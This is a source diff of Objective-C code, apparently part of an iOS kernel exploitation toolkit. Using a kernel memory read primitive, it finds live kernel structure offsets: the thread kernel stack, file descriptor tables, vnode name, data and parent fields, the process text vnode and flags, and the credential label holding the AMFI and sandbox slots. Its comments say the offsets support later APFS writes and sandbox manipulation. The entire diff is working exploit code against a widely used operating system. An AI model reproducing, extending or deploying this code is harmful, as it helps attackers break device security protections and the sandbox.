@@ -10,15 +10,20 @@
 #import "offsets_24a94425.h"
 
 #import <dlfcn.h>
+#import <fcntl.h>
+#import <limits.h>
 #import <mach-o/dyld.h>
 #import <mach/mach.h>
 #import <pthread.h>
 #import <string.h>
+#import <sys/stat.h>
 #import <unistd.h>
 
 extern int proc_listpids(uint32_t type, uint32_t typeInfo,
                          void *buffer, int bufferSize);
 extern int proc_name(int pid, void *buffer, uint32_t bufferSize);
+extern int proc_pidinfo(int pid, int flavor, uint64_t arg,
+                        void *buffer, int buffersize);
 
 enum {
     RCProcAllPIDs = 1,
@@ -214,6 +219,85 @@ static BOOL RCSnapPointer(const uint8_t *buf, size_t size, uint32_t fieldOff,
     return NO;
 }
 
+// kstackptr lives in machine_thread near upcb/contextData and holds the thread's
+// blocked kernel stack saved-state frame. Every blocked thread satisfies the
+// same frame relationship Cyanide already relies on in RCDuoA13TROSlot:
+// fp at kstack + (spOffset - 0x10) and saved sp at kstack + spOffset, with
+// sp < fp < kstack and all three inside the thread's kernel stack window.
+// Require one candidate offset to satisfy that relationship on >= 3 distinct
+// threads of our own task with zero confirmations on any other candidate.
+static BOOL RCResolveKstackPtrOffset(RCDemoLayout *layout, uint64_t firstThread,
+                                     const uint8_t *firstBuf, size_t firstSize)
+{
+    enum { RCKStackMin = 0x120, RCKStackMax = 0x178,
+           RCKStackSlots = (RCKStackMax - RCKStackMin) / 8 + 1 };
+    uint32_t counts[RCKStackSlots] = {0};
+    uint64_t visited[32] = {0};
+    size_t visitedCount = 0;
+    uint64_t cur = firstThread;
+    const uint32_t bits = layout->kernel_va_bits;
+    const uint32_t chain = layout->thread_task_threads;
+    const uint32_t spOff = layout->arm_kernel_saved_state_sp;
+    if (!spOff || spOff < 0x10 || !chain) return NO;
+
+    while (cur && visitedCount < 32) {
+        BOOL seen = NO;
+        for (size_t k = 0; k < visitedCount; ++k)
+            if (visited[k] == cur) { seen = YES; break; }
+        if (seen) break;
+        visited[visitedCount++] = cur;
+
+        uint8_t tw[0x80];
+        if (visitedCount == 1 && firstBuf && firstSize >= 0x180) {
+            memcpy(tw, firstBuf + 0x100, sizeof(tw));
+        } else if (!RCRead(cur + 0x100, tw, sizeof(tw))) {
+            break;
+        }
+        for (uint32_t s = 0; s < RCKStackSlots; ++s) {
+            uint32_t off = RCKStackMin + s * 8;
+            uint64_t raw = 0;
+            memcpy(&raw, tw + (off - 0x100), sizeof(raw));
+            uint64_t kstack = RCPointerForAccess(raw, bits);
+            if (!RCKernelPointer(kstack, bits) || (kstack & 7)) continue;
+            uint8_t frames[0x20] = {0};
+            if (!RCRead(kstack + (spOff - 0x10), frames, sizeof(frames)))
+                continue;
+            uint64_t fpRaw = 0, spRaw = 0;
+            memcpy(&fpRaw, frames, sizeof(fpRaw));
+            memcpy(&spRaw, frames + 0x10, sizeof(spRaw));
+            uint64_t fp = RCPointerForAccess(fpRaw, bits);
+            uint64_t sp = RCPointerForAccess(spRaw, bits);
+            if (RCKernelPointer(fp, bits) && RCKernelPointer(sp, bits) &&
+                sp < fp && fp < kstack && (kstack - sp) <= 0x10000) {
+                counts[s]++;
+            }
+        }
+
+        // task_threads is a LIST_ENTRY chain: le_next holds the next thread_t
+        // base pointer (or NULL / queue head at the end), never a link address.
+        uint64_t nextThread = 0;
+        if (!RCReadPointer(cur + chain, bits, &nextThread) ||
+            nextThread == layout->self_task + layout->task_threads ||
+            nextThread == firstThread) break;
+        if (!RCKernelPointer(nextThread, bits) || (nextThread & 7)) break;
+        cur = nextThread;
+    }
+
+    uint32_t bestSlot = UINT32_MAX, bestCount = 0, othersNonZero = 0;
+    for (uint32_t s = 0; s < RCKStackSlots; ++s) {
+        if (counts[s] > bestCount) {
+            bestSlot = s;
+            bestCount = counts[s];
+        }
+    }
+    if (bestSlot == UINT32_MAX || bestCount < 3) return NO;
+    for (uint32_t s = 0; s < RCKStackSlots; ++s)
+        if (s != bestSlot && counts[s] != 0) othersNonZero++;
+    if (othersNonZero != 0) return NO;
+    layout->thread_machine_kstackptr = RCKStackMin + bestSlot * 8;
+    return YES;
+}
+
 static BOOL RCResolveTaskAndThread(RCDemoLayout *layout, NSString **error)
 {
     uint64_t procRO = 0;
@@ -242,7 +326,7 @@ static BOOL RCResolveTaskAndThread(RCDemoLayout *layout, NSString **error)
         !RCRead(thread, threadBuf, sizeof(threadBuf))) {
         return RCFail(error, @"live proc/task/thread anchors did not resolve");
     }
-    for (uint32_t threadTRO = 0x408; threadTRO <= 0x428;
+    for (uint32_t threadTRO = 0x3d0; threadTRO <= 0x448;
          threadTRO += 8) {
         uint32_t chain = threadTRO - 0x10;
         uint64_t predecessor = 0;
@@ -314,11 +398,16 @@ static BOOL RCResolveTaskAndThread(RCDemoLayout *layout, NSString **error)
         layout->thread_mach_exc_os_reason + 0x10;
     layout->thread_options = 0xc8;
     layout->thread_machine_flags = 0x100;
-    layout->thread_machine_kstackptr = 0x150;
+    layout->arm_kernel_saved_state_sp = 0x60;
+    layout->thread_machine_kstackptr = 0;
+    if (!RCResolveKstackPtrOffset(layout, thread, threadBuf,
+                                  sizeof(threadBuf))) {
+        return RCFail(error,
+            @"live thread kstackptr frame proof was not unique");
+    }
     layout->thread_rop_pid = layout->kernel_va_bits == 42 ? 0x1d0 : 0;
     layout->thread_jop_pid = layout->thread_rop_pid ?
         layout->thread_rop_pid + 8 : 0;
-    layout->arm_kernel_saved_state_sp = 0x60;
     layout->target = layout->kernel_va_bits == 42 ?
         RCDemoTargetDuo : RCDemoTargetLegacy;
     return YES;
@@ -356,6 +445,310 @@ static BOOL RCResolveIPC(RCDemoLayout *layout, NSString **error)
     return YES;
 }
 
+static BOOL RCReadKernelCString(uint64_t addr, uint32_t bits,
+                                char *out, size_t cap)
+{
+    if (!RCKernelPointer(addr, bits) || cap < 2) return NO;
+    size_t pageRem = (size_t)getpagesize() -
+        ((size_t)addr & ((size_t)getpagesize() - 1));
+    size_t n = 64;
+    if (n > cap - 1) n = cap - 1;
+    if (n > pageRem) n = pageRem;
+    if (n < 2) return NO;
+    uint8_t buf[64];
+    if (!RCRead(addr, buf, n)) return NO;
+    size_t len = 0;
+    while (len < n && buf[len] != 0) {
+        uint8_t c = buf[len];
+        if (c < 0x20 || c > 0x7e) return NO;
+        ++len;
+    }
+    if (len == 0 || len >= n) return NO;
+    memcpy(out, buf, len);
+    out[len] = 0;
+    return YES;
+}
+
+static BOOL RCVnodeNameEquals(uint64_t vnode, uint32_t vNameOff, uint32_t bits,
+                              const char *expected)
+{
+    uint64_t namePtr = 0;
+    char str[64];
+    if (!vnode || !expected ||
+        !RCReadPointer(vnode + vNameOff, bits, &namePtr)) return NO;
+    if (!RCReadKernelCString(namePtr, bits, str, sizeof(str))) return NO;
+    return strcmp(str, expected) == 0;
+}
+
+// Prove the offsets.m globals that RemoteCall's struct does not carry, using
+// only read-only kernel reads and independent ground truths on this boot:
+//  - p_fd / fd_ofiles / fp_glob / fg_data / v_name: our own freshly created,
+//    uniquely named temporary file opened via open(2). Only the exact chain
+//    reaches a vnode whose name string equals that unique basename.
+//  - fd_cdir: chdir("/usr") then find the filedesc slot whose vnode is named
+//    "usr" (cwd restored immediately afterwards).
+//  - v_data: vnode slot whose APFS fsnode ino/uid/gid/mode all equal fstat(2)
+//    of our open temporary file at the exact offsets terminus_sbx uses.
+//  - p_textvp: proc slot pointing to a vnode named after our own executable
+//    on self AND named "launchd" on pid 1's proc.
+//  - v_parent: launchd text vnode slot pointing to the "sbin" directory vnode.
+//  - ucred_cr_label: ucred slot pointing to a label object whose AMFI slot
+//    (+0x08) is a kernel pointer and sandbox slot (+0x10) is pointer-or-NULL,
+//    identically on self ucred and launchd ucred.
+//  - p_flag (+4 p_stat): proc slot whose p_stat byte equals libproc's
+//    pbi_status on self and every other process proc_pidinfo can inspect,
+//    and lies in {1,2,3} (PM_SIDL..PM_SSLEEP) for running launchd.
+// Every field requires exactly one matching candidate; any ambiguity leaves
+// fileOffsetsReady == 0 and offsets.m keeps its existing defaults (and APFS
+// writes still verify fsnode fields against stat() before writing).
+static const char *gRCFileProofFail;
+
+#define RCF_FAIL(msg) do { gRCFileProofFail = (msg); goto done; } while (0)
+
+static BOOL RCResolveFileOffsets(RCDemoLayout *layout)
+{
+    layout->fileOffsetsReady = 0;
+    gRCFileProofFail = "start";
+    if (!layout || !layout->self_proc) { gRCFileProofFail = "no self_proc"; return NO; }
+    const uint32_t bits = layout->kernel_va_bits;
+
+    uint64_t lproc = 0;
+    if (!RCResolveProc(layout, 1, &lproc, NULL)) { gRCFileProofFail = "pid 1 not found via PID hash"; return NO; }
+    uint8_t selfBuf[0x640], lBuf[0x640];
+    if (!RCRead(layout->self_proc, selfBuf, sizeof(selfBuf)) ||
+        !RCRead(lproc, lBuf, sizeof(lBuf))) { gRCFileProofFail = "proc snapshot read failed"; return NO; }
+
+    NSString *execName = [[[NSBundle mainBundle] executablePath]
+        lastPathComponent];
+    if (!execName.length)
+        execName = [[NSProcessInfo processInfo] processName];
+    if (!execName.length) { gRCFileProofFail = "no executable name"; return NO; }
+
+    // Open a uniquely named file in our sandbox so its vnode name is known.
+    uint32_t rnd = arc4random();
+    char path[PATH_MAX];
+    snprintf(path, sizeof(path), "%s/cyfd%08x.bin",
+             NSTemporaryDirectory().UTF8String, rnd);
+    int fd = open(path, O_CREAT | O_EXCL | O_RDWR | O_CLOEXEC, 0600);
+    if (fd < 0) { gRCFileProofFail = "temp file open failed"; return NO; }
+    const char *baseName = strrchr(path, '/');
+    baseName = baseName ? baseName + 1 : path;
+    struct stat st;
+    BOOL stOK = (fstat(fd, &st) == 0);
+
+    uint32_t mFd = 0, mOf = 0, mFp = 0, mFg = 0, mVn = 0, tupleMatches = 0;
+    uint64_t mVnode = 0, mFdesc = 0;
+    if (stOK) {
+        for (uint32_t pfd = 0x80; pfd <= 0x120; pfd += 8) {
+            uint64_t fdesc = 0;
+            if (!RCSnapPointer(selfBuf, sizeof(selfBuf), pfd, bits, &fdesc))
+                continue;
+            uint8_t fdBuf[0x60];
+            if (!RCRead(fdesc, fdBuf, sizeof(fdBuf))) continue;
+            for (uint32_t ofOff = 0x20; ofOff <= 0x38; ofOff += 8) {
+                uint64_t ofiles = 0, fileproc = 0;
+                if (!RCSnapPointer(fdBuf, sizeof(fdBuf), ofOff, bits, &ofiles))
+                    continue;
+                if (!RCReadPointer(ofiles + 8ULL * (uint64_t)fd, bits,
+                                   &fileproc)) continue;
+                uint8_t fpBuf[0x20];
+                if (!RCRead(fileproc, fpBuf, sizeof(fpBuf))) continue;
+                for (uint32_t fpOff = 0x08; fpOff <= 0x18; fpOff += 8) {
+                    uint64_t glob = 0;
+                    if (!RCSnapPointer(fpBuf, sizeof(fpBuf), fpOff, bits,
+                                       &glob)) continue;
+                    uint8_t fgBuf[0x40];
+                    if (!RCRead(glob, fgBuf, sizeof(fgBuf))) continue;
+                    for (uint32_t fgOff = 0x30; fgOff <= 0x38; fgOff += 8) {
+                        uint64_t vn = 0;
+                        if (!RCSnapPointer(fgBuf, sizeof(fgBuf), fgOff, bits,
+                                           &vn)) continue;
+                        for (uint32_t vnOff = 0xa8; vnOff <= 0xc8; vnOff += 8) {
+                            if (!RCVnodeNameEquals(vn, vnOff, bits, baseName))
+                                continue;
+                            ++tupleMatches;
+                            mFd = pfd; mOf = ofOff; mFp = fpOff; mFg = fgOff;
+                            mVn = vnOff; mVnode = vn; mFdesc = fdesc;
+                        }
+                    }
+                }
+            }
+        }
+    }
+    if (tupleMatches != 1) RCF_FAIL("fd tuple ambiguous");
+
+    // fd_cdir via chdir("/usr"), always restoring the original cwd.
+    uint32_t cdMatches = 0, mCd = 0;
+    char cwd[PATH_MAX];
+    BOOL haveCwd = (getcwd(cwd, sizeof(cwd)) != NULL);
+    BOOL cdChanged = NO;
+    if (haveCwd && chdir("/usr") == 0) {
+        cdChanged = YES;
+        uint8_t fdBuf[0x60];
+        if (RCRead(mFdesc, fdBuf, sizeof(fdBuf))) {
+            for (uint32_t off = 0x30; off <= 0x58; off += 8) {
+                uint64_t vn = 0;
+                if (!RCSnapPointer(fdBuf, sizeof(fdBuf), off, bits, &vn))
+                    continue;
+                if (RCVnodeNameEquals(vn, mVn, bits, "usr")) {
+                    ++cdMatches;
+                    mCd = off;
+                }
+            }
+        }
+    }
+    if (cdChanged) chdir(cwd);
+    if (!cdChanged || cdMatches != 1) RCF_FAIL("fd_cdir unique match failed");
+
+    // v_data via exact APFS fsnode identity fields against fstat.
+    uint32_t vdMatches = 0, mVData = 0;
+    for (uint32_t d = 0xc8; d <= 0xf0; d += 8) {
+        uint64_t fs = 0;
+        if (!RCReadPointer(mVnode + d, bits, &fs)) continue;
+        uint8_t fsBuf[0x8c];
+        if (!RCRead(fs, fsBuf, sizeof(fsBuf))) continue;
+        uint64_t ino = 0;
+        uint32_t uid = 0, gid = 0;
+        uint16_t mode = 0;
+        memcpy(&ino, fsBuf + 0x08, sizeof(ino));
+        memcpy(&uid, fsBuf + 0x80, sizeof(uid));
+        memcpy(&gid, fsBuf + 0x84, sizeof(gid));
+        memcpy(&mode, fsBuf + 0x88, sizeof(mode));
+        if (ino == (uint64_t)st.st_ino &&
+            uid == (uint32_t)st.st_uid &&
+            gid == (uint32_t)st.st_gid &&
+            mode == (uint16_t)st.st_mode) {
+            ++vdMatches;
+            mVData = d;
+        }
+    }
+    if (vdMatches != 1) RCF_FAIL("v_data fsnode stat match failed");
+
+    // p_textvp on both self and pid 1.
+    uint32_t textMatches = 0, mTextVp = 0;
+    uint64_t mLTextVnode = 0;
+    for (uint32_t off = 0x500; off <= 0x5c0; off += 8) {
+        uint64_t vpSelf = 0, vpL = 0;
+        if (!RCSnapPointer(selfBuf, sizeof(selfBuf), off, bits, &vpSelf) ||
+            !RCSnapPointer(lBuf, sizeof(lBuf), off, bits, &vpL)) continue;
+        if (!RCVnodeNameEquals(vpSelf, mVn, bits, execName.UTF8String))
+            continue;
+        if (!RCVnodeNameEquals(vpL, mVn, bits, "launchd")) continue;
+        ++textMatches;
+        mTextVp = off;
+        mLTextVnode = vpL;
+    }
+    if (textMatches != 1) RCF_FAIL("p_textvp unique match failed");
+
+    // v_parent via launchd's parent directory ("sbin").
+    uint32_t vpMatches = 0, mVParent = 0;
+    for (uint32_t pOff = 0xa0; pOff <= 0xe0; pOff += 8) {
+        uint64_t pv = 0;
+        if (!RCReadPointer(mLTextVnode + pOff, bits, &pv)) continue;
+        if (RCVnodeNameEquals(pv, mVn, bits, "sbin")) {
+            ++vpMatches;
+            mVParent = pOff;
+        }
+    }
+    if (vpMatches != 1) RCF_FAIL("v_parent unique match failed");
+
+    // ucred cr_label on self and launchd.
+    uint64_t roSelf = 0, ucredSelf = 0, roL = 0, ucredL = 0;
+    if (!RCReadPointer(layout->self_proc + layout->proc_ro, bits, &roSelf) ||
+        !RCReadPointer(roSelf + 0x30, bits, &ucredSelf) ||
+        !RCReadPointer(lproc + layout->proc_ro, bits, &roL) ||
+        !RCReadPointer(roL + 0x30, bits, &ucredL)) RCF_FAIL("ucred chain read failed");
+    uint8_t uSelf[0xa0], uL[0xa0];
+    if (!RCRead(ucredSelf, uSelf, sizeof(uSelf)) ||
+        !RCRead(ucredL, uL, sizeof(uL))) RCF_FAIL("ucred block read failed");
+    uint32_t labelMatches = 0, mCrLabel = 0;
+    for (uint32_t off = 0x58; off <= 0x98; off += 8) {
+        uint64_t l1 = 0, l2 = 0;
+        if (!RCSnapPointer(uSelf, sizeof(uSelf), off, bits, &l1) ||
+            !RCSnapPointer(uL, sizeof(uL), off, bits, &l2)) continue;
+        uint64_t amfi1 = 0, amfi2 = 0;
+        if (!RCReadPointer(l1 + 0x08, bits, &amfi1) ||
+            !RCReadPointer(l2 + 0x08, bits, &amfi2)) continue;
+        uint64_t sbRaw1 = 0, sbRaw2 = 0;
+        if (!RCRead(l1 + 0x10, &sbRaw1, sizeof(sbRaw1)) ||
+            !RCRead(l2 + 0x10, &sbRaw2, sizeof(sbRaw2))) continue;
+        uint64_t sb1 = RCPointerForAccess(sbRaw1, bits);
+        uint64_t sb2 = RCPointerForAccess(sbRaw2, bits);
+        if ((sbRaw1 != 0 && !RCKernelPointer(sb1, bits)) ||
+            (sbRaw2 != 0 && !RCKernelPointer(sb2, bits))) continue;
+        ++labelMatches;
+        mCrLabel = off;
+    }
+    if (labelMatches != 1) RCF_FAIL("cr_label unique match failed");
+
+    // p_flag / p_stat via libproc pbi_status ground truths.
+    struct { uint32_t flags; uint32_t status; uint8_t rest[256]; } bi;
+    memset(&bi, 0, sizeof(bi));
+    if (proc_pidinfo(getpid(), 3, 0, &bi, (int)sizeof(bi)) < 8) RCF_FAIL("p_flag self pbi_status unavailable");
+    uint32_t extraStatus[8];
+    uint64_t extraKprocs[8] = {0};
+    size_t realExtra = 0;
+    pid_t pids[128];
+    int pbytes = proc_listpids(RCProcAllPIDs, 0, pids, (int)sizeof(pids));
+    if (pbytes > 0) {
+        size_t pcount = (size_t)pbytes / sizeof(pid_t);
+        for (size_t i = 0; i < pcount && realExtra < 8; ++i) {
+            pid_t p = pids[i];
+            if (p <= 1 || p == getpid()) continue;
+            struct { uint32_t flags; uint32_t status; uint8_t rest[256]; } ebi;
+            memset(&ebi, 0, sizeof(ebi));
+            if (proc_pidinfo(p, 3, 0, &ebi, (int)sizeof(ebi)) < 8) continue;
+            uint64_t kp = 0;
+            if (!RCResolveProc(layout, p, &kp, NULL)) continue;
+            extraKprocs[realExtra] = kp;
+            extraStatus[realExtra] = ebi.status & 0xff;
+            ++realExtra;
+        }
+    }
+    uint32_t flagMatches = 0, mFlag = 0;
+    for (uint32_t off = 0x420; off <= 0x4a0; off += 4) {
+        uint32_t flagSelf = 0;
+        uint8_t stSelf = 0, stL = 0;
+        memcpy(&flagSelf, selfBuf + off, sizeof(flagSelf));
+        stSelf = selfBuf[off + 4];
+        stL = lBuf[off + 4];
+        if (!flagSelf || stSelf != (bi.status & 0xff) ||
+            stL < 1 || stL > 3) continue;
+        BOOL allExtra = YES;
+        for (size_t r = 0; r < realExtra; ++r) {
+            uint8_t rb = 0;
+            if (!RCRead(extraKprocs[r] + off + 4, &rb, sizeof(rb)) ||
+                rb != (uint8_t)extraStatus[r]) {
+                allExtra = NO;
+                break;
+            }
+        }
+        if (!allExtra) continue;
+        ++flagMatches;
+        mFlag = off;
+    }
+    if (flagMatches != 1) RCF_FAIL("p_flag unique match failed");
+
+    layout->proc_p_fd = mFd;
+    layout->proc_p_flag = mFlag;
+    layout->proc_p_textvp = mTextVp;
+    layout->ucred_cr_label = mCrLabel;
+    layout->fd_ofiles = mOf;
+    layout->fd_cdir = mCd;
+    layout->fp_glob = mFp;
+    layout->fg_data = mFg;
+    layout->vnode_v_name = mVn;
+    layout->vnode_v_data = mVData;
+    layout->vnode_v_parent = mVParent;
+    layout->fileOffsetsReady = 1;
+    gRCFileProofFail = NULL;
+
+done:
+    close(fd);
+    unlink(path);
+    return layout->fileOffsetsReady != 0;
+}
+
 static BOOL RCDyldSharedCacheSlide(uint32_t *slide)
 {
     Dl_info info = {0};
@@ -381,12 +774,12 @@ static BOOL RCResolveSharedCacheSlide(RCDemoLayout *layout, NSString **error)
     uint32_t selected = 0;
     // On static-less targets Effective() is the only source Duo uses for
     // task_shared_region_slide (RCDiscoverA13TaskSharedSlideOffset only runs
-    // on two static targets). The field can sit outside 0x620..0x660 (e.g.
-    // 0x618 on A13, higher offsets on wider tasks). Scan the whole plausible
-    // task range 0x500..0x6fc in one block read, falling back to per-word
-    // reads if the block spans a page boundary. Unique match still required.
-    enum { RCSlideScanStart = 0x500, RCSlideScanEnd = 0x6fc };
-    uint8_t slideWindow[0x200] = {0};
+    // on two static targets). The field can sit outside 0x620..0x660 (real
+    // static rows span 0x494..0x840). Scan 0x480..0x880 in one block read,
+    // falling back to per-word reads if the block spans a page boundary.
+    // Unique match still required.
+    enum { RCSlideScanStart = 0x480, RCSlideScanEnd = 0x880 };
+    uint8_t slideWindow[0x400] = {0};
     if (RCRead(layout->self_task + RCSlideScanStart, slideWindow,
                sizeof(slideWindow))) {
         for (uint32_t offset = RCSlideScanStart; offset <= RCSlideScanEnd;
@@ -806,6 +1199,23 @@ BOOL RCDemoResolveTarget(NSString **error)
     if (layout.target != RCDemoTargetDuo &&
         !KRWDuoRemoteCallTargetIsA13(KRWDuoRemoteCallCurrentTarget())) {
         (void)RCResolveSharedCacheSlide(&layout, NULL);
+    }
+    // Non-fatal file/vnode/sandbox proof pass: RemoteCall Effective() does
+    // not depend on these fields, and offsets.m only applies them when
+    // fileOffsetsReady != 0. Cache by kernel base so repeated session starts
+    // in the same boot do not repeat the proof reads.
+    {
+        static RCDemoLayout cachedFileProof;
+        static uint64_t cachedFileProofBase;
+        if (cachedFileProofBase == info.kernelBase &&
+            cachedFileProof.fileOffsetsReady) {
+            memcpy(&layout.fileOffsetsReady, &cachedFileProof.fileOffsetsReady,
+                   sizeof(RCDemoLayout) -
+                   offsetof(RCDemoLayout, fileOffsetsReady));
+        } else if (RCResolveFileOffsets(&layout)) {
+            cachedFileProof = layout;
+            cachedFileProofBase = info.kernelBase;
+        }
     }
     gLayout = layout;
     gLayoutReady = YES;
@@ -1228,6 +1638,21 @@ NSString *KRWDuoRemoteCallLiveOffsetReport(void)
             "control_port=0x%x rop=0x%x jop=0x%x\n",
             live.allproc, live.thread_machine_user_state,
             live.thread_control_port, live.thread_rop_pid, live.thread_jop_pid];
+    }
+    [r appendFormat:@"live kstackptr=0x%x file_offsets_proven=%d\n",
+        live.thread_machine_kstackptr, layout->fileOffsetsReady ? 1 : 0];
+    if (!layout->fileOffsetsReady) {
+        [r appendFormat:@"file proof not ready: %s\n",
+            gRCFileProofFail ? gRCFileProofFail : "not yet proven"];
+    }
+    if (layout->fileOffsetsReady) {
+        [r appendFormat:@"proven file/vnode/label: p_fd=0x%x p_flag=0x%x "
+            "p_textvp=0x%x cr_label=0x%x ofiles=0x%x cdir=0x%x v_name=0x%x "
+            "v_data=0x%x v_parent=0x%x\n",
+            layout->proc_p_fd, layout->proc_p_flag, layout->proc_p_textvp,
+            layout->ucred_cr_label, layout->fd_ofiles, layout->fd_cdir,
+            layout->vnode_v_name, layout->vnode_v_data,
+            layout->vnode_v_parent];
     }
     return r;
 }
